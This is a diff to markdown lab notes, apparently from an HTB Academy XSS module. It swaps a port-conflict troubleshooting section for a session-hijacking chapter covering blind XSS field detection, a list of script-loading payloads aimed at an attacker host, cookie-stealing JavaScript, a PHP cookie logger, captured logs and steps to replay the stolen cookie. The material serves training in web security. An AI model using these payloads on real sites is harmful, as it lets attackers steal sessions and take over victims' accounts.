@@ -26,7 +26,10 @@
 - Login Form Injection
 - Cleaning Up
 - Credential Stealing
-- Troubleshooting Example: Port Conflict
+### 🍪 Chapter 9: Session Hijacking
+- Blind XSS Detection
+- Loading a Remote Script
+- Stealing the Session Cookie
 
 ---
 
@@ -775,118 +778,120 @@ cat creds.txt
 
 </details>
 
+</details>
+
+---
+
 <details>
-<summary><h3>Troubleshooting Example: Port Conflict</h3></summary>
+<summary><h2>🍪 Session Hijacking</h2></summary>
 
-Real walkthrough of `nc -lvnp 80` failing with `Address already in use` on an HTB Academy target, and the reasoning followed to resolve it.
+Modern web applications use cookies to maintain a user's session across visits, so the user only has to log in once. If an attacker obtains the victim's cookie data from their browser, they may gain logged-in access to the victim's account without knowing their credentials.
 
-**1. Identify what is holding the port:**
+With the ability to execute JavaScript in the victim's browser, cookies can be collected and sent to an attacker-controlled server to hijack the logged-in session — a **Session Hijacking** (aka **Cookie Stealing**) attack.
 
-<table width="100%">
-<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
-<tr><td width="20%">
+<details>
+<summary><h3>Blind XSS Detection</h3></summary>
 
-**`kali@kali:~$`**
+A **Blind XSS** vulnerability is triggered on a page the attacker doesn't have access to. It commonly occurs in forms only accessible to certain users (e.g., Admins):
 
-</td><td>
-
-```bash
-sudo ss -tlnp | grep ':80 '
-```
-
-</td></tr>
-<tr><td colspan="2">
-
----
-
-```bash
-# LISTEN 0 100 ATTACKER_IP:80 0.0.0.0:*
-# users:(("python3",pid=78186,...),("python3",pid=60792,...),("python3",pid=18111,...),("python3",pid=3370,...))
-```
-
-</td></tr>
-</table>
-
-**2. Resolve the PID to a process/command** before killing anything:
-
-<table width="100%">
-<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
-<tr><td width="20%">
-
-**`kali@kali:~$`**
-
-</td><td>
-
-```bash
-ps -fp 78186,60792,18111,3370
-```
-
-</td></tr>
-<tr><td colspan="2">
-
----
-
-```bash
-# UID    PID    PPID  CMD
-# htb-ac 3370   1     python3 -m websockify ATTACKER_IP...
-# htb-ac 18111  3370  python3 -m websockify ATTACKER_IP...
-# htb-ac 60792  3370  python3 -m websockify ATTACKER_IP...
-# htb-ac 78186  3370  python3 -m websockify ATTACKER_IP...
-```
-
-</td></tr>
-</table>
-
-| Finding | Conclusion |
+| Example form | Context |
 |---|---|
-| `apache2` service stopped (`systemctl stop apache2`) | Port 80 still occupied — Apache was not the owner. |
-| PID 3370 is the parent of the other three `websockify` PIDs | `websockify` is platform infrastructure bridging the browser's WebSocket connection to the pwnbox, not a user-started service. |
-| `kill 3370` (parent websockify process) | Disconnected the browser session from the pwnbox entirely — confirms it was load-bearing infrastructure, not safe to kill. |
+| Contact Forms | |
+| Reviews | |
+| User Details | |
+| Support Tickets | |
+| HTTP `User-Agent` header | |
 
-**3. Resolution:** since port 80 is permanently occupied by `websockify` on this platform, use an alternate port for both the listener and the injected form's `action`, instead of fighting for port 80:
+Target: a **User Registration** form (name, username, password, email, website). Submitting a test entry returns:
 
 <table width="100%">
-<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
-<tr><td width="20%">
+<tr><td> 🎯 <b>Target URL</b> </td></tr>
+<tr><td>
 
-**`kali@kali:~$`**
-
-</td><td>
-
-```bash
-sudo nc -lvnp 4444
+```
+http://SERVER_IP:PORT/hijacking/index.php
 ```
 
 </td></tr>
 </table>
+
+```
+Thank you for registering.
+An Admin will review your registration request.
+```
+
+Since the submission is only ever viewed by an Admin in a panel the attacker has no access to, the standard approach of injecting a payload and watching for an alert box doesn't work. Two problems follow:
+
+1. Which specific field is vulnerable — any of them may execute the payload.
+2. Which XSS payload will work — the page may be vulnerable, but the payload itself may not match the injection context.
+
+</details>
+
+<details>
+<summary><h3>Loading a Remote Script</h3></summary>
+
+A `<script>` tag can load a remote JS file by URL:
 
 <table width="100%">
 <tr><td> 🗄️ <b>HTML</b> </td></tr>
 <tr><td>
 
 ```html
-<form action=http://OUR_IP:4444>
+<script src="http://OUR_IP/script.js"></script>
 ```
 
 </td></tr>
 </table>
 
-> **NOTE:** Ports above 1024 don't require `sudo` to bind.
+Renaming the requested file to the name of the field being tested identifies which field is vulnerable once the request lands on the attacker's server:
 
-**4. Switching to the PHP listener on the same alternate port** — if the port is still reported as in use, check for a leftover/suspended `nc` process from a previous attempt before assuming a new conflict:
+<table width="100%">
+<tr><td> 🗄️ <b>HTML</b> </td></tr>
+<tr><td>
+
+```html
+<script src="http://OUR_IP/username"></script>
+```
+
+</td></tr>
+</table>
+
+A request for `/username` confirms the `username` field is vulnerable. Candidate payloads to test per field (from PayloadsAllTheThings):
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML/JS</b> </td></tr>
+<tr><td>
+
+```html
+<script src=http://OUR_IP></script>
+'><script src=http://OUR_IP></script>
+"><script src=http://OUR_IP></script>
+javascript:eval('var a=document.createElement(\'script\');a.src=\'http://OUR_IP\';document.body.appendChild(a)')
+<script>function b(){eval(this.responseText)};a=new XMLHttpRequest();a.addEventListener("load", b);a.open("GET", "//OUR_IP");a.send();</script>
+<script>$.getScript("http://OUR_IP")</script>
+```
+
+</td></tr>
+</table>
+
+> **NOTE:** Blind XSS has a higher success rate against **DOM XSS**-type vulnerabilities, since source code access allows crafting a precise injection — unlike here, where the backend handling is unknown.
+
+> **TIP:** Fields with backend/frontend validation (e.g. an email field requiring a valid format) and fields unlikely to reflect cleartext (e.g. a hashed password field) can usually be skipped, reducing the number of fields to test.
+
+Start a listener before sending payloads:
 
 <table width="100%">
 <tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
 <tr><td width="20%">
 
-**`kali@kali:~$`**
+**`Roothulhu@htb[/htb]$`**
 
 </td><td>
 
 ```bash
-jobs
-sudo ss -tlnp | grep ':4444 '
-sudo php -S 0.0.0.0:4444
+mkdir /tmp/tmpserver
+cd /tmp/tmpserver
+sudo php -S 0.0.0.0:80
 ```
 
 </td></tr>
@@ -895,16 +900,198 @@ sudo php -S 0.0.0.0:4444
 ---
 
 ```bash
-# [Thu Dec  3 21:44:11 2026] PHP 8.4.16 Development Server (http://0.0.0.0:4444) started
-# [Thu Dec  3 21:45:41 2026] ATTACKER_IP:35400 Accepted
-# [Thu Dec  3 21:45:41 2026] ATTACKER_IP:35400 [302]: GET /?username=myuser&password=mypass&submit=Login
-# [Thu Dec  3 21:45:41 2026] ATTACKER_IP:35400 Closing
+# PHP 7.4.15 Development Server (http://0.0.0.0:80) started
 ```
 
 </td></tr>
 </table>
 
-**Key takeaway:** not every process bound to a port is a service safe to kill — on shared/platform environments, check parent process and command line (`ps -fp`, `pstree -aps`) before terminating, and prefer switching to an unused port over fighting platform infrastructure for the default one.
+Submit each payload in every candidate field, appending the field name after `OUR_IP`:
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML</b> </td></tr>
+<tr><td>
+
+```html
+<script src=http://OUR_IP/fullname></script>
+<script src=http://OUR_IP/username></script>
+```
+
+</td></tr>
+</table>
+
+A call received on the listener confirms both the working payload and the vulnerable field name.
+
+> **NOTE:** The payload list above are **syntax variants**, not per-field assignments — each one targets a different injection context (no quotes, single quote breakout, double quote breakout, `javascript:` URI scheme, etc.), since the reflection context of each field is unknown beforehand. Testing strategy: submit **one syntax variant at a time, applied to every candidate field simultaneously** (each pointed at its own field name), then check the listener. If nothing responds, repeat the submission with the **next syntax variant** across all fields — never mix variants across fields in the same round, since a non-response then gives no information about which variable (field vs. syntax) was wrong.
+
+> **NOTE:** The `javascript:eval(...)` variant only executes if the field is reflected inside a URI-accepting attribute (e.g. `href`, `src`) — it will not execute if the field lands in plain HTML text, where an HTML-breakout variant (`'>` / `">`) is required instead.
+
+</details>
+
+<details>
+<summary><h3>Stealing the Session Cookie</h3></summary>
+
+Once a working payload and vulnerable field are identified, exploitation follows the same structure as the Phishing attack: a JavaScript payload sends data to the attacker, and a PHP script on the attacker's server parses it.
+
+JavaScript payloads to grab and send the session cookie (PayloadsAllTheThings):
+
+<table width="100%">
+<tr><td> 🗄️ <b>JavaScript</b> </td></tr>
+<tr><td>
+
+```javascript
+document.location='http://OUR_IP/index.php?c='+document.cookie;
+new Image().src='http://OUR_IP/index.php?c='+document.cookie;
+```
+
+</td></tr>
+</table>
+
+The `Image()` variant is preferred — it simply adds an image element to the page, rather than navigating to the attacker's page (which looks more suspicious to the victim).
+
+Save the payload as `script.js` **on the attacker's machine**, in the same directory the PHP server will serve from:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+nano script.js
+```
+
+</td></tr>
+</table>
+
+<table width="100%">
+<tr><td> 🗄️ <b>JavaScript — script.js</b> </td></tr>
+<tr><td>
+
+```javascript
+new Image().src='http://OUR_IP/index.php?c='+document.cookie
+```
+
+</td></tr>
+</table>
+
+Update the working Blind XSS payload found earlier to load this script:
+
+<table width="100%">
+<tr><td> 🗄️ <b>HTML</b> </td></tr>
+<tr><td>
+
+```html
+<script src=http://OUR_IP/script.js></script>
+```
+
+</td></tr>
+</table>
+
+Since multiple cookie headers may be received across requests/victims, a PHP script splits and logs them cleanly instead of relying on raw terminal output. Save it **in the same directory as `script.js`**, since the PHP built-in server only serves files from its current working directory:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+nano index.php
+```
+
+</td></tr>
+</table>
+
+<table width="100%">
+<tr><td> 🗄️ <b>PHP — index.php</b> </td></tr>
+<tr><td>
+
+```php
+<?php
+if (isset($_GET['c'])) {
+    $list = explode(";", $_GET['c']);
+    foreach ($list as $key => $value) {
+        $cookie = urldecode($value);
+        $file = fopen("cookies.txt", "a+");
+        fputs($file, "Victim IP: {$_SERVER['REMOTE_ADDR']} | Cookie: {$cookie}\n");
+        fclose($file);
+    }
+}
+?>
+```
+
+</td></tr>
+</table>
+
+Re-run the PHP server **from that same directory** with the updated script:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+sudo php -S 0.0.0.0:80
+```
+
+</td></tr>
+</table> Once the victim views the page, two requests land on the server — one for `script.js`, and the follow-up carrying the cookie:
+
+<table width="100%">
+<tr><td colspan="2"> 📥 <b>Captured Requests</b> </td></tr>
+<tr><td colspan="2">
+
+```
+10.10.10.10:52798 [200]: /script.js
+10.10.10.10:52799 [200]: /index.php?c=cookie=f904f93c949d19d870911bf8b05fe7b2
+```
+
+</td></tr>
+</table>
+
+The cookie log file:
+
+<table width="100%">
+<tr><td colspan="2"> ⚔️ <b>bash — Linux - AttackHost</b> </td></tr>
+<tr><td width="20%">
+
+**`Roothulhu@htb[/htb]$`**
+
+</td><td>
+
+```bash
+cat cookies.txt
+```
+
+</td></tr>
+<tr><td colspan="2">
+
+---
+
+```bash
+# Victim IP: 10.10.10.1 | Cookie: cookie=f904f93c949d19d870911bf8b05fe7b2
+```
+
+</td></tr>
+</table>
+
+**Using the stolen cookie:** navigate to the login page, open the **Storage** panel in Firefox DevTools (`Shift+F9`), click **+** to add a new cookie, and set:
+
+| Field | Value |
+|---|---|
+| Name | part before `=` in the stolen cookie (e.g. `cookie`) |
+| Value | part after `=` (e.g. `f904f93c949d19d870911bf8b05fe7b2`) |
+| Path | matching the application's path (e.g. `/hijacking`) |
+
+Refreshing the page after setting the cookie grants access as the victim.
 
 </details>
 
